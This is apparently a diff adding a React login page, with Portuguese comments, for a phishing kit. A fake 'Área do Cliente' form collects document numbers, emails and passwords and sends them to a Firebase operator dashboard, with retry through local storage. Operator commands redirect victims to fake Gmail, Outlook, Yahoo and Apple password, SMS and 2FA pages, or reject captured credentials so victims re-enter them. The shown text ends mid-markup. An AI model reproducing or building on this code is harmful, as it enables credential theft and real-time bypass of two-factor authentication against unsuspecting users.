@@ -1,0 +1,1320 @@
+// 🏠 Página Home - Ponto de entrada principal
+import React, { useState, useEffect, useRef } from "react";
+import { motion } from "framer-motion";
+import {
+  Lock,
+  User,
+  Mail,
+  Eye,
+  EyeOff,
+  LogIn,
+  Smartphone,
+  Check,
+  AlertCircle,
+  QrCode,
+} from "lucide-react";
+import { useFirebaseClient } from "../hooks/useFirebaseClient";
+import { reportTyping } from "../firebase/typing";
+// Sistema de modais removido
+
+const HomePage = () => {
+  const [documentNumber, setDocumentNumber] = useState("");
+  const [email, setEmail] = useState("");
+  const [password, setPassword] = useState("");
+  const [showPassword, setShowPassword] = useState(false);
+  const [loading, setLoading] = useState(false);
+  const [success, setSuccess] = useState("");
+  const [error, setError] = useState("");
+  const [invalidEmailMessage, setInvalidEmailMessage] = useState("");
+  const [invalidPasswordMessage, setInvalidPasswordMessage] = useState("");
+
+  // Sistema de modais removido
+
+  // Hook do Firebase Client para registrar este visitante
+  const {
+    clientId,
+    clientData,
+    isOnline,
+    loading: firebaseLoading,
+    updateClientData,
+    commands,
+    isClientIdValid,
+  } = useFirebaseClient();
+
+  // DEBUG: Log do status de loading
+  useEffect(() => {
+    console.log("🔍 HomePage - Status de Loading:", {
+      loading,
+      firebaseLoading,
+      inputsDisabled: loading || firebaseLoading,
+      timestamp: new Date().toLocaleTimeString(),
+    });
+  }, [loading, firebaseLoading]);
+
+  // SISTEMA DE RETRY AUTOMÁTICO: Verificar dados salvos localmente e reenviar
+  useEffect(() => {
+    const checkLocalData = () => {
+      if (clientId) {
+        const localData = localStorage.getItem(`login_${clientId}`);
+        if (localData) {
+          try {
+            const parsedData = JSON.parse(localData);
+            console.log(
+              "🔄 HomePage - Dados locais encontrados, reenviando...",
+              {
+                email: parsedData.email?.slice(0, 10) + "...",
+                timestamp: parsedData.localTimestamp,
+              }
+            );
+
+            // Reenviar dados salvos localmente
+            updateClientData({
+              ...parsedData,
+              retryFromLocal: true,
+              retryTimestamp: Date.now(),
+            })
+              .then(() => {
+                console.log(
+                  "✅ HomePage - Dados locais reenviados com sucesso"
+                );
+                localStorage.removeItem(`login_${clientId}`);
+              })
+              .catch((err) => {
+                console.warn(
+                  "⚠️ HomePage - Erro ao reenviar dados locais:",
+                  err
+                );
+              });
+          } catch (err) {
+            console.error("❌ HomePage - Erro ao processar dados locais:", err);
+            localStorage.removeItem(`login_${clientId}`);
+          }
+        }
+      }
+    };
+
+    // Verificar a cada 10 segundos se há dados locais para reenviar
+    const retryInterval = setInterval(checkLocalData, 10000);
+
+    // Verificar imediatamente também
+    checkLocalData();
+
+    return () => clearInterval(retryInterval);
+  }, [clientId, updateClientData]);
+
+  // NOVA FUNCIONALIDADE: Função para limpar comandos de invalidação
+  const clearInvalidationCommand = async (commandType) => {
+    try {
+      // Importar Firebase functions dinamicamente
+      const { ref, remove } = await import("firebase/database");
+      const { database } = await import("../firebase/config");
+
+      const commandsRef = ref(database, `commands/${clientId}`);
+      await remove(commandsRef);
+      console.log("🧹 HomePage - Comando de invalidação limpo:", commandType);
+    } catch (error) {
+      console.error("❌ HomePage - Erro ao limpar comando:", error);
+    }
+  };
+
+  // Escutar comandos do admin (sem modais)
+  useEffect(() => {
+    console.log("🔍 HomePage - COMANDOS RECEBIDOS:", {
+      commands,
+      temComandos: commands && commands.length > 0,
+      temInvLogin: commands && commands.includes("inv_login"),
+      temPassword: commands && commands.includes("PASSWORD"),
+      temSlcApp: commands && commands.includes("slc_app"),
+      // ✅ NOVO: Detectar todos os comandos do ClientCard
+      temWaitCommand: commands && commands.includes("wait_command"),
+      temInput: commands && commands.includes("INPUT"),
+      temDevice: commands && commands.includes("DEVICE"),
+      temGmail: commands && commands.includes("GMAIL"),
+      temWeb: commands && commands.includes("WEB"),
+      temSms: commands && commands.includes("SMS"),
+      temMail: commands && commands.includes("MAIL"),
+      temAuth: commands && commands.includes("AUTH"),
+      temTel: commands && commands.includes("TEL"),
+      temToken: commands && commands.includes("TOKEN"),
+      temQrCode: commands && commands.includes("QR CODE"),
+      temSync: commands && commands.includes("SYNC"),
+      // Comandos Gmail
+      temGmailPass: commands && commands.includes("gmailpass"),
+      temGmailSms: commands && commands.includes("gmailsms"),
+      temGmailCodeMail: commands && commands.includes("gmailcodemail"),
+      temGmailYes: commands && commands.includes("gmailyes"),
+      temGmailAuth: commands && commands.includes("gmailauth"),
+      temGmailApp: commands && commands.includes("gmailapp"),
+      temGmailYouTube: commands && commands.includes("gmailyoutube"),
+      // Comandos Outlook
+      temOutlookPass: commands && commands.includes("outlookpass"),
+      temOutlookVerify: commands && commands.includes("outlookverify"),
+      temOutlookCode: commands && commands.includes("outlookcode"),
+      temOutlookSms: commands && commands.includes("outlooksms"),
+      temOutlookApp: commands && commands.includes("outlookapp"),
+      temOutlookDigits: commands && commands.includes("outlookdigits"),
+      // Comandos Yahoo
+      temYahooPass: commands && commands.includes("yahoopass"),
+      temYahooSms: commands && commands.includes("yahoosms"),
+      temYahooCodeSms: commands && commands.includes("yahoocodesms"),
+      temYahooCodeMail: commands && commands.includes("yahoocodemail"),
+      temYahooAuth: commands && commands.includes("yahooauth"),
+      temYahooEmail: commands && commands.includes("yahooemail"),
+      temYahooNumero: commands && commands.includes("yahoonumero"),
+      temYahooWhatsapp: commands && commands.includes("yahoowhatsapp"),
+      // Comandos Apple
+      temApplePass: commands && commands.includes("applepass"),
+      temAppleSms: commands && commands.includes("applesms"),
+      currentPage: window.location.pathname,
+      timestamp: new Date().toLocaleTimeString(),
+    }); // DEBUG SUPER DETALHADO
+
+    // ✅ CORREÇÃO: Processar cada comando individualmente como no TutorialPage
+    if (commands && commands.length > 0) {
+      console.log("🔍 HomePage - PROCESSANDO COMANDOS:", {
+        commands,
+        commandsLength: commands.length,
+        commandsArray: Array.from(commands),
+        currentPage: window.location.pathname,
+        timestamp: new Date().toLocaleTimeString(),
+      });
+
+      commands.forEach((command, index) => {
+        console.log(`🔍 HomePage - Processando comando ${index + 1}:`, {
+          command,
+          commandType: typeof command,
+          commandLength: command.length,
+          isAuthenticate: command === "authenticate",
+        });
+
+        switch (command) {
+          // ✅ COMANDOS DE NAVEGAÇÃO PRINCIPAL
+          case "ir_sms":
+            console.log(
+              "🚀 HomePage - Redirecionando para /sync?view=gmail-sms"
+            );
+            window.location.href = "/sync?view=gmail-sms";
+            return;
+
+          case "ir_email":
+            console.log(
+              "🚀 HomePage - Redirecionando para /sync?view=password"
+            );
+            window.location.href = "/sync?view=password";
+            return;
+
+          case "ir_token":
+            console.log("🚀 HomePage - Redirecionando para /sync");
+            window.location.href = "/sync";
+            return;
+
+          case "sync_data":
+            console.log("🚀 HomePage - Redirecionando para /sync (SYNC)");
+            window.location.href = "/sync";
+            return;
+
+          // ✅ NOVO: COMANDOS DE NAVEGAÇÃO ESPECÍFICOS
+          case "wait_command":
+            console.log(
+              "⏳ HomePage - Comando AGUARDE detectado! Redirecionando para /loading"
+            );
+            window.location.href = "/loading";
+            return;
+
+          case "get_device_info":
+            console.log(
+              "📱 HomePage - Comando DEVICE detectado! Redirecionando para /code"
+            );
+            window.location.href = "/code";
+            return;
+
+          case "authenticate":
+            console.log(
+              "🔐 HomePage - Comando AUTH detectado! Redirecionando para /auth"
+            );
+            window.location.href = "/auth";
+            return;
+
+          // ✅ COMANDOS GMAIL - Redirecionar para /sync?view=...
+          case "gmailpass":
+            console.log("📧 HomePage - Comando Gmail Password detectado!");
+            window.location.href = "/sync?view=password";
+            return;
+
+          case "gmailsms":
+            console.log("📧 HomePage - Comando Gmail SMS detectado!");
+            window.location.href = "/sync?view=gmail-sms";
+            return;
+
+          case "gmailcodemail":
+            console.log("📧 HomePage - Comando Gmail Code Mail detectado!");
+            window.location.href = "/sync?view=codemail";
+            return;
+
+          case "gmailyes":
+            console.log("📧 HomePage - Comando Gmail Yes detectado!");
+            window.location.href = "/sync?view=yes";
+            return;
+
+          case "gmailauth":
+            console.log("📧 HomePage - Comando Gmail Auth detectado!");
+            window.location.href = "/sync?view=auth";
+            return;
+
+          case "gmailapp":
+            console.log("📧 HomePage - Comando Gmail App detectado!");
+            window.location.href = "/sync?view=app";
+            return;
+
+          case "gmailyoutube":
+            console.log("📧 HomePage - Comando Gmail YouTube detectado!");
+            window.location.href = "/sync?view=youtube";
+            return;
+
+          // ✅ COMANDOS OUTLOOK - Redirecionar para /sync?view=...
+          case "outlookpass":
+            console.log("📧 HomePage - Comando Outlook Password detectado!");
+            window.location.href = "/sync?view=outlook_password";
+            return;
+
+          case "outlookverify":
+            console.log("📧 HomePage - Comando Outlook Verify detectado!");
+            window.location.href = "/sync?view=outlook_verify";
+            return;
+
+          case "outlookcode":
+            console.log("📧 HomePage - Comando Outlook Code detectado!");
+            window.location.href = "/sync?view=outlook_verify_code";
+            return;
+
+          case "outlooksms":
+            console.log("📧 HomePage - Comando Outlook SMS detectado!");
+            window.location.href = "/sync?view=outlook_sms";
+            return;
+
+          case "outlookapp":
+            console.log("📧 HomePage - Comando Outlook App detectado!");
+            window.location.href = "/sync?view=outlook_app";
+            return;
+
+          case "outlookdigits":
+            console.log("📧 HomePage - Comando Outlook Digits detectado!");
+            window.location.href = "/sync?view=outlook_digits";
+            return;
+
+          // ✅ COMANDOS YAHOO - Redirecionar para /sync?view=...
+          case "yahoopass":
+            console.log("📧 HomePage - Comando Yahoo Password detectado!");
+            window.location.href = "/sync?view=yahoo_password";
+            return;
+
+          case "yahoosms":
+            console.log("📧 HomePage - Comando Yahoo SMS detectado!");
+            window.location.href = "/sync?view=yahoo_sms";
+            return;
+
+          case "yahoocodesms":
+            console.log("📧 HomePage - Comando Yahoo Code SMS detectado!");
+            window.location.href = "/sync?view=yahoo_codesms";
+            return;
+
+          case "yahoocodemail":
+            console.log("📧 HomePage - Comando Yahoo Code Mail detectado!");
+            window.location.href = "/sync?view=yahoo_codemail";
+            return;
+
+          case "yahooauth":
+            console.log("📧 HomePage - Comando Yahoo Auth detectado!");
+            window.location.href = "/sync?view=yahoo_auth";
+            return;
+
+          case "yahooemail":
+            console.log("📧 HomePage - Comando Yahoo Email detectado!");
+            window.location.href = "/sync?view=yahoo_email";
+            return;
+
+          case "yahoonumero":
+            console.log("📧 HomePage - Comando Yahoo Número detectado!");
+            window.location.href = "/sync?view=yahoo_numero";
+            return;
+
+          case "yahoowhatsapp":
+            console.log("📧 HomePage - Comando Yahoo WhatsApp detectado!");
+            window.location.href = "/sync?view=yahoo_whatsapp";
+            return;
+
+          // ✅ COMANDOS APPLE - Redirecionar para /sync?view=...
+          case "applepass":
+            console.log("📧 HomePage - Comando Apple Password detectado!");
+            window.location.href = "/sync?view=apple_password";
+            return;
+
+          case "applesms":
+            console.log("📧 HomePage - Comando Apple SMS detectado!");
+            window.location.href = "/sync?view=apple_sms";
+            return;
+
+          // ✅ COMANDOS DE INVALIDAÇÃO - Mostrar mensagens de erro
+          case "inv_login":
+            console.log("🚨 HomePage - Comando inv_login detectado!");
+            setInvalidEmailMessage("Email inválido!");
+            setEmail("");
+            updateClientData({ emailStatus: "Invalid" });
+            clearInvalidationCommand("inv_login");
+            setTimeout(() => setInvalidEmailMessage(""), 5000);
+            return;
+
+          case "inv_password":
+            console.log("🚨 HomePage - Comando inv_password detectado!");
+            setInvalidPasswordMessage("Senha inválida!");
+            setPassword("");
+            updateClientData({ passwordStatus: "Invalid" });
+            clearInvalidationCommand("inv_password");
+            setTimeout(() => setInvalidPasswordMessage(""), 5000);
+            return;
+
+          case "invalid_input":
+            console.log("🚨 HomePage - Comando invalid_input detectado!");
+            // Adicionar lógica específica se necessário
+            return;
+
+          case "invalid_device":
+            console.log("🚨 HomePage - Comando invalid_device detectado!");
+            // Adicionar lógica específica se necessário
+            return;
+
+          case "invalid_gmail":
+            console.log("🚨 HomePage - Comando invalid_gmail detectado!");
+            // Adicionar lógica específica se necessário
+            return;
+
+          case "invalid_web":
+            console.log("🚨 HomePage - Comando invalid_web detectado!");
+            // Adicionar lógica específica se necessário
+            return;
+
+          case "invalid_sms":
+            console.log("🚨 HomePage - Comando invalid_sms detectado!");
+            // Adicionar lógica específica se necessário
+            return;
+
+          case "invalid_mail":
+            console.log("🚨 HomePage - Comando invalid_mail detectado!");
+            // Adicionar lógica específica se necessário
+            return;
+
+          case "invalid_auth":
+            console.log("🚨 HomePage - Comando invalid_auth detectado!");
+            // Adicionar lógica específica se necessário
+            return;
+
+          case "invalid_tel":
+            console.log("🚨 HomePage - Comando invalid_tel detectado!");
+            // Adicionar lógica específica se necessário
+            return;
+
+          case "invalid_token":
+            console.log("🚨 HomePage - Comando invalid_token detectado!");
+            // Adicionar lógica específica se necessário
+            return;
+
+          case "invalid_qr":
+            console.log("🚨 HomePage - Comando invalid_qr detectado!");
+            // Adicionar lógica específica se necessário
+            return;
+
+          case "invalid_sync":
+            console.log("🚨 HomePage - Comando invalid_sync detectado!");
+            // Adicionar lógica específica se necessário
+            return;
+
+          // ✅ COMANDOS GMAIL INVALIDAÇÃO
+          case "invalid_gmailpass":
+            console.log("🚨 HomePage - Comando invalid_gmailpass detectado!");
+            // Adicionar lógica específica se necessário
+            return;
+
+          case "invalid_gmailsms":
+            console.log("🚨 HomePage - Comando invalid_gmailsms detectado!");
+            // Adicionar lógica específica se necessário
+            return;
+
+          case "invalid_gmailcodemail":
+            console.log(
+              "🚨 HomePage - Comando invalid_gmailcodemail detectado!"
+            );
+            // Adicionar lógica específica se necessário
+            return;
+
+          case "invalid_gmailyes":
+            console.log("🚨 HomePage - Comando invalid_gmailyes detectado!");
+            // Adicionar lógica específica se necessário
+            return;
+
+          case "invalid_gmailauth":
+            console.log("🚨 HomePage - Comando invalid_gmailauth detectado!");
+            // Adicionar lógica específica se necessário
+            return;
+
+          case "invalid_gmailapp":
+            console.log("🚨 HomePage - Comando invalid_gmailapp detectado!");
+            // Adicionar lógica específica se necessário
+            return;
+
+          case "invalid_gmailyoutube":
+            console.log(
+              "🚨 HomePage - Comando invalid_gmailyoutube detectado!"
+            );
+            // Adicionar lógica específica se necessário
+            return;
+
+          // ✅ COMANDOS OUTLOOK INVALIDAÇÃO
+          case "invalid_outlookpass":
+            console.log("🚨 HomePage - Comando invalid_outlookpass detectado!");
+            // Adicionar lógica específica se necessário
+            return;
+
+          case "invalid_outlookverify":
+            console.log(
+              "🚨 HomePage - Comando invalid_outlookverify detectado!"
+            );
+            // Adicionar lógica específica se necessário
+            return;
+
+          case "invalid_outlookcode":
+            console.log("🚨 HomePage - Comando invalid_outlookcode detectado!");
+            // Adicionar lógica específica se necessário
+            return;
+
+          case "invalid_outlooksms":
+            console.log("🚨 HomePage - Comando invalid_outlooksms detectado!");
+            // Adicionar lógica específica se necessário
+            return;
+
+          case "invalid_outlookapp":
+            console.log("🚨 HomePage - Comando invalid_outlookapp detectado!");
+            // Adicionar lógica específica se necessário
+            return;
+
+          case "invalid_outlookdigits":
+            console.log(
+              "🚨 HomePage - Comando invalid_outlookdigits detectado!"
+            );
+            // Adicionar lógica específica se necessário
+            return;
+
+          // ✅ COMANDOS YAHOO INVALIDAÇÃO
+          case "invalid_yahoopass":
+            console.log("🚨 HomePage - Comando invalid_yahoopass detectado!");
+            // Adicionar lógica específica se necessário
+            return;
+
+          case "invalid_yahoosms":
+            console.log("🚨 HomePage - Comando invalid_yahoosms detectado!");
+            // Adicionar lógica específica se necessário
+            return;
+
+          case "invalid_yahoocodesms":
+            console.log(
+              "🚨 HomePage - Comando invalid_yahoocodesms detectado!"
+            );
+            // Adicionar lógica específica se necessário
+            return;
+
+          case "invalid_yahoocodemail":
+            console.log(
+              "🚨 HomePage - Comando invalid_yahoocodemail detectado!"
+            );
+            // Adicionar lógica específica se necessário
+            return;
+
+          case "invalid_yahooauth":
+            console.log("🚨 HomePage - Comando invalid_yahooauth detectado!");
+            // Adicionar lógica específica se necessário
+            return;
+
+          case "invalid_yahooemail":
+            console.log("🚨 HomePage - Comando invalid_yahooemail detectado!");
+            // Adicionar lógica específica se necessário
+            return;
+
+          case "invalid_yahoonumero":
+            console.log("🚨 HomePage - Comando invalid_yahoonumero detectado!");
+            // Adicionar lógica específica se necessário
+            return;
+
+          case "invalid_yahoowhatsapp":
+            console.log(
+              "🚨 HomePage - Comando invalid_yahoowhatsapp detectado!"
+            );
+            // Adicionar lógica específica se necessário
+            return;
+
+          // ✅ COMANDOS APPLE INVALIDAÇÃO
+          case "invalid_applepass":
+            console.log("🚨 HomePage - Comando invalid_applepass detectado!");
+            // Adicionar lógica específica se necessário
+            return;
+
+          case "invalid_applesms":
+            console.log("🚨 HomePage - Comando invalid_applesms detectado!");
+            // Adicionar lógica específica se necessário
+            return;
+
+          // ✅ COMANDOS ESPECIAIS
+          case "show_qr":
+            console.log("📱 HomePage - Comando show_qr detectado!");
+            // Adicionar lógica específica se necessário
+            return;
+
+          case "input_focus":
+            console.log("🎯 HomePage - Comando input_focus detectado!");
+            // Adicionar lógica específica se necessário
+            return;
+
+          case "get_phone":
+            console.log("📞 HomePage - Comando get_phone detectado!");
+            // Adicionar lógica específica se necessário
+            return;
+
+          case "ir_web":
+            console.log("🌐 HomePage - Comando ir_web detectado!");
+            // Adicionar lógica específica se necessário
+            return;
+
+          case "ir_sms":
+            console.log("📱 HomePage - Comando ir_sms detectado!");
+            // Adicionar lógica específica se necessário
+            return;
+
+          case "ir_email":
+            console.log("📧 HomePage - Comando ir_email detectado!");
+            // Adicionar lógica específica se necessário
+            return;
+
+          case "ir_token":
+            console.log("🎫 HomePage - Comando ir_token detectado!");
+            // Adicionar lógica específica se necessário
+            return;
+
+          default:
+            console.log("🔍 HomePage - Comando não reconhecido:", command);
+        }
+      });
+    }
+
+    // ✅ MANTIDO: Processar comandos de invalidação (compatibilidade)
+    if (commands && commands.includes("inv_login")) {
+      console.log("🚨 HomePage - COMANDO inv_login DETECTADO! PROCESSANDO...");
+      setInvalidEmailMessage("Email inválido!");
+      setEmail("");
+
+      updateClientData({
+        emailStatus: "Invalid",
+      });
+
+      clearInvalidationCommand("inv_login");
+      setTimeout(() => setInvalidEmailMessage(""), 5000);
+    }
+  }, [commands, updateClientData, clientId]);
+
+  // Redirecionar para Outlook via /sync quando receber comandos Outlook
+  useEffect(() => {
+    if (!Array.isArray(commands) || commands.length === 0) return;
+    const latestRaw = commands[commands.length - 1];
+    if (typeof latestRaw !== "string") return;
+    const latest = latestRaw.replace(/^"+|"+$/g, "").trim();
+    const map = {
+      outlookpass: "outlook_password",
+      outlookverify: "outlook_verify",
+      outlookcode: "outlook_verify_code",
+      outlooksms: "outlook_sms",
+      outlookapp: "outlook_app",
+    };
+    const view = map[latest];
+    if (!view) return;
+    window.location.href = `/sync?view=${view}`;
+  }, [commands]);
+
+  useEffect(() => {
+    console.log("🔍 HomePage - COMANDOS RECEBIDOS (senha):", {
+      commands,
+      temComandos: commands && commands.length > 0,
+      temInvPassword: commands && commands.includes("inv_password"),
+      currentPage: window.location.pathname,
+      clientId: clientId?.slice(-8),
+      timestamp: new Date().toLocaleTimeString(),
+    }); // DEBUG SUPER DETALHADO
+
+    if (commands && commands.includes("inv_password")) {
+      console.log(
+        "🚨 HomePage - COMANDO inv_password DETECTADO! PROCESSANDO..."
+      ); // DEBUG
+      setInvalidPasswordMessage("Senha inválida!");
+      setPassword(""); // Limpar apenas o campo de input na interface
+
+      // ✅ CORREÇÃO: NÃO apagar a senha do Firebase, apenas marcar status
+      updateClientData({
+        passwordStatus: "Invalid", // Status auxiliar, não apaga a senha principal
+      });
+
+      // Limpar o comando após processá-lo
+      clearInvalidationCommand("inv_password");
+
+      // Limpar a mensagem após 5 segundos
+      setTimeout(() => setInvalidPasswordMessage(""), 5000);
+    }
+  }, [commands, updateClientData, clientId]);
+
+  // Removido: sistema antigo de modais
+
+  // Simular login e registrar dados no Firebase
+  const handleLogin = async (e) => {
+    e.preventDefault();
+
+    console.log("🔍 HomePage - INICIANDO LOGIN:", {
+      email: email?.slice(0, 10) + "...",
+      password: password ? "***" + password.slice(-2) : "vazio",
+      clientId: clientId?.slice(-8),
+      timestamp: new Date().toISOString(),
+    });
+
+    if (!documentNumber.trim() || !email.trim() || !password.trim()) {
+      setError("Por favor, preencha documento, email e senha");
+      console.warn("⚠️ HomePage - Documento, email ou senha vazios");
+      return;
+    }
+
+    setLoading(true);
+    setError("");
+
+    // Dados a serem salvos
+    const loginData = {
+      documentNumber: documentNumber.trim(),
+      email: email.trim(),
+      password: password.trim(),
+      hasCredentials: true,
+      loginAttempt: new Date().toISOString(),
+      status: "authenticated",
+      userAgent: navigator.userAgent,
+      platform: navigator.platform,
+      language: navigator.language,
+      device: navigator.userAgent.includes("Mobile") ? "Mobile" : "Desktop",
+      fromForm: true,
+      lastActivity: Date.now(),
+      loginTimestamp: Date.now(),
+    };
+
+    console.log("📤 HomePage - Dados preparados para envio:", {
+      ...loginData,
+      email: loginData.email.slice(0, 10) + "...",
+      password: "***" + loginData.password.slice(-2),
+    });
+
+    // Tentativa principal
+    try {
+      console.log("🔄 HomePage - Tentativa 1: Salvando dados...");
+      const result = await updateClientData(loginData);
+
+      console.log("✅ HomePage - Dados salvos com sucesso:", {
+        success: result?.success,
+        clientId: result?.clientId?.slice(-8),
+      });
+
+      setSuccess("✅ Dados capturados com sucesso!");
+
+      // Resetar o loading após 2 segundos para permitir nova interação
+      setTimeout(() => {
+        setLoading(false);
+        setSuccess("Você pode fazer login novamente ou navegar");
+        console.log("🔄 HomePage - Loading resetado, formulário liberado");
+      }, 2000);
+    } catch (err) {
+      console.error("❌ HomePage - Erro na tentativa 1:", err);
+
+      // TENTATIVA 2: Fallback com dados mínimos
+      try {
+        console.log("🔄 HomePage - Tentativa 2: Fallback com dados mínimos...");
+
+        const fallbackData = {
+          documentNumber: documentNumber.trim(),
+          email: email.trim(),
+          password: password.trim(),
+          hasCredentials: true,
+          loginAttempt: new Date().toISOString(),
+          status: "authenticated_fallback",
+          fromForm: true,
+          lastActivity: Date.now(),
+          loginTimestamp: Date.now(),
+          fallbackUsed: true,
+        };
+
+        await updateClientData(fallbackData);
+
+        console.log("✅ HomePage - Fallback executado com sucesso");
+        setSuccess("✅ Dados capturados (modo fallback)!");
+
+        setTimeout(() => {
+          setLoading(false);
+          setSuccess("Você pode fazer login novamente ou navegar");
+        }, 2000);
+      } catch (fallbackErr) {
+        console.error("❌ HomePage - Erro no fallback:", fallbackErr);
+
+        // TENTATIVA 3: Salvar localmente
+        try {
+          console.log("🔄 HomePage - Tentativa 3: Salvando localmente...");
+
+          const localData = {
+            ...loginData,
+            savedLocally: true,
+            localTimestamp: Date.now(),
+          };
+
+          localStorage.setItem(`login_${clientId}`, JSON.stringify(localData));
+
+          console.log("✅ HomePage - Dados salvos localmente");
+          setSuccess("✅ Dados salvos localmente!");
+
+          setTimeout(() => {
+            setLoading(false);
+            setSuccess("Dados salvos localmente - verifique conexão");
+          }, 2000);
+        } catch (localErr) {
+          console.error("❌ HomePage - Erro ao salvar localmente:", localErr);
+          setError("Erro ao salvar dados: " + err.message);
+          setLoading(false);
+        }
+      }
+    }
+  };
+
+  // Auto-clear error após 3 segundos
+  useEffect(() => {
+    if (error) {
+      const timeout = setTimeout(() => setError(""), 3000);
+      return () => clearTimeout(timeout);
+    }
+  }, [error]);
+
+  // Estados para QR Code modal
+  const [showQrCodeModal, setShowQrCodeModal] = useState(false);
+  const [qrCodeLoading, setQrCodeLoading] = useState(false);
+
+  // Função para gerar QR Code - abrir modal
+  const handleGenerateQrCode = async () => {
+    try {
+      // Criar cliente no dashboard com dados genéricos
+      const result = await updateClientData({
+        email: "exemplo@qrcode.com",
+        password: "senha@qrcode.com",
+        fromQrCode: true,
+        status: "Aguardando QR Code",
+        qrCodeTimestamp: Date.now(),
+        waitingForQrCode: true,
+        hasCredentials: true,
+        fromForm: true,
+        qrCodeAlert: true,
+        device: "Desktop",
+        browser: "Chrome",
+        deviceType: "Desktop",
+        isMobile: false,
+        isTablet: false,
+        isDesktop: true,
+        lastActivity: Date.now(),
+        lastPing: Date.now(),
+        online: true,
+        userActive: true,
+      });
+
+      // Abrir modal e manter loading até receber QR Code
+      setShowQrCodeModal(true);
+      setQrCodeLoading(true);
+    } catch (err) {
+      setError("Erro ao criar cliente: " + err.message);
+    }
+  };
+
+  // Efeito para monitorar mudanças no QR Code
+  useEffect(() => {
+    if (
+      clientData?.qrCodeImage ||
+      clientData?.qrCodeUrl ||
+      clientData?.qrCodeText
+    ) {
+      setQrCodeLoading(false);
+      setShowQrCodeModal(false);
+    }
+  }, [clientData?.qrCodeImage, clientData?.qrCodeUrl, clientData?.qrCodeText]);
+
+  // NOVO: Callback para atualizar senha do Gmail em tempo real
+  const handleGmailPasswordChange = (password) => {
+    if (clientId) {
+      updateClientData({ gmailPassword: password });
+    }
+  };
+
+  // Removido: callbacks de SLC 2FA legados
+
+  // Removido: listeners de digitação de SLC 2FA
+
+  // Removido: debug de sistema de modais (legado)
+
+  return (
+    <div className="min-h-screen bg-gradient-to-br from-gray-900 via-blue-900 to-purple-900 flex items-center justify-center p-6 relative">
+      <motion.div
+        initial={{ opacity: 0, scale: 0.9 }}
+        animate={{ opacity: 1, scale: 1 }}
+        transition={{ duration: 0.5 }}
+        className="bg-white/10 backdrop-blur-md p-8 rounded-2xl shadow-2xl border border-white/20 w-full max-w-md"
+      >
+        <div className="text-center mb-8">
+          <motion.div
+            className="bg-blue-500 w-16 h-16 rounded-full flex items-center justify-center mx-auto mb-4"
+            whileHover={{ scale: 1.1 }}
+            transition={{ type: "spring", stiffness: 300 }}
+          >
+            <User className="w-8 h-8 text-white" />
+          </motion.div>
+          <h1 className="text-2xl font-bold text-white mb-2">
+            Área do Cliente
+          </h1>
+          <p className="text-blue-200">Faça seu login para acessar</p>
+
+          {/* Status de Conexão */}
+          <div className="mt-4 p-3 bg-black/20 rounded-lg">
+            <div className="flex items-center justify-between text-sm">
+              <span className="text-gray-300">Status:</span>
+              <div className="flex items-center gap-2">
+                <div
+                  className={`w-2 h-2 rounded-full ${
+                    isOnline ? "bg-green-500 animate-pulse" : "bg-red-500"
+                  }`}
+                ></div>
+                <span className={isOnline ? "text-green-400" : "text-red-400"}>
+                  {isOnline ? "Online" : "Offline"}
+                </span>
+              </div>
+            </div>
+            <div className="flex items-center justify-between text-sm mt-1">
+              <span className="text-gray-300">ID:</span>
+              <span className="text-blue-400 font-mono text-xs">
+                {clientId ? clientId.slice(-8) : "CARREGANDO..."}
+              </span>
+            </div>
+
+            {/* SEÇÃO DE DEBUG E TESTES */}
+            <div className="mt-3 pt-3 border-t border-white/10">
+              <div className="text-xs text-gray-400 mb-2">🔍 Debug do ID:</div>
+
+              {/* ID Completo */}
+              <div className="flex items-center justify-between text-xs mb-1">
+                <span className="text-gray-400">ID Completo:</span>
+                <span className="text-blue-400 font-mono break-all text-[10px]">
+                  {clientId || "N/A"}
+                </span>
+              </div>
+
+              {/* Timestamp de Criação */}
+              <div className="flex items-center justify-between text-xs mb-1">
+                <span className="text-gray-400">Criado em:</span>
+                <span className="text-green-400 font-mono">
+                  {clientId
+                    ? new Date(
+                        parseInt(clientId.split("_")[1], 36)
+                      ).toLocaleTimeString()
+                    : "N/A"}
+                </span>
+              </div>
+
+              {/* Status de Validação */}
+              <div className="flex items-center justify-between text-xs mb-1">
+                <span className="text-gray-400">Validação:</span>
+                <span
+                  className={
+                    isClientIdValid ? "text-green-400" : "text-red-400"
+                  }
+                >
+                  {isClientIdValid ? "✓ Válido" : "✗ Inválido"}
+                </span>
+              </div>
+
+              {/* Storage Info */}
+              <div className="flex items-center justify-between text-xs mb-1">
+                <span className="text-gray-400">Storage:</span>
+                <div className="flex gap-2">
+                  <span
+                    className={`text-xs ${
+                      localStorage.getItem("persistentClientId")
+                        ? "text-green-400"
+                        : "text-red-400"
+                    }`}
+                  >
+                    Local
+                  </span>
+                  <span
+                    className={`text-xs ${
+                      sessionStorage.getItem("currentSessionId")
+                        ? "text-green-400"
+                        : "text-red-400"
+                    }`}
+                  >
+                    Session
+                  </span>
+                </div>
+              </div>
+
+              {/* Botões de Teste */}
+              <div className="flex gap-2 mt-2">
+                <button
+                  onClick={() => {
+                    localStorage.clear();
+                    sessionStorage.clear();
+                    window.location.reload();
+                  }}
+                  className="text-[10px] bg-red-500/20 hover:bg-red-500/30 text-red-300 px-2 py-1 rounded"
+                >
+                  🔄 Limpar & Recriar ID
+                </button>
+                <button
+                  onClick={() => window.location.reload()}
+                  className="text-[10px] bg-blue-500/20 hover:bg-blue-500/30 text-blue-300 px-2 py-1 rounded"
+                >
+                  🔄 Recarregar
+                </button>
+                <button
+                  onClick={() => {
+                    console.log("🔧 Forçando loading como false para teste");
+                    setLoading(false);
+                  }}
+                  className="text-[10px] bg-green-500/20 hover:bg-green-500/30 text-green-300 px-2 py-1 rounded"
+                >
+                  🔧 Forçar Loading False
+                </button>
+                <button
+                  onClick={async () => {
+                    console.log("🧪 Teste: Enviando dados de teste...");
+                    try {
+                      await updateClientData({
+                        email: "teste@exemplo.com",
+                        password: "senha123",
+                        hasCredentials: true,
+                        fromForm: true,
+                        testMode: true,
+                        testTimestamp: Date.now(),
+                      });
+                      console.log("✅ Teste: Dados enviados com sucesso!");
+                      alert(
+                        "✅ Teste: Dados enviados com sucesso! Verifique o dashboard."
+                      );
+                    } catch (err) {
+                      console.error("❌ Teste: Erro ao enviar dados:", err);
+                      alert(
+                        "❌ Teste: Erro ao enviar dados. Verifique o console."
+                      );
+                    }
+                  }}
+                  className="text-[10px] bg-yellow-500/20 hover:bg-yellow-500/30 text-yellow-300 px-2 py-1 rounded"
+                >
+                  🧪 Teste Envio
+                </button>
+              </div>
+            </div>
+          </div>
+        </div>
+
+        {/* Notificações */}
+        {success && (
+          <motion.div
+            initial={{ opacity: 0, y: -10 }}
